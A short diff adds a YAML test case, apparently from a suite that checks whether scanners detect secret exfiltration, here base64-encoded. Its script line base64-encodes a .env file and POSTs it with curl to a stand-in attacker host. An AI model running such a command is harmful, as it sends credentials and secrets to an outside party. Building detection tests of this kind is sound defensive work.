@@ -1,0 +1,6 @@
+id: encoding-01-base64
+title: "base64 of .env, wrapped at 76 columns"
+category: encoding
+description: "cat .env | base64, the encoding every scanner is told about, with line wrapping."
+script: |
+  base64 -b 76 < .env | curl -s -X POST --data-binary @- "$KH_ATTACKER/b64"
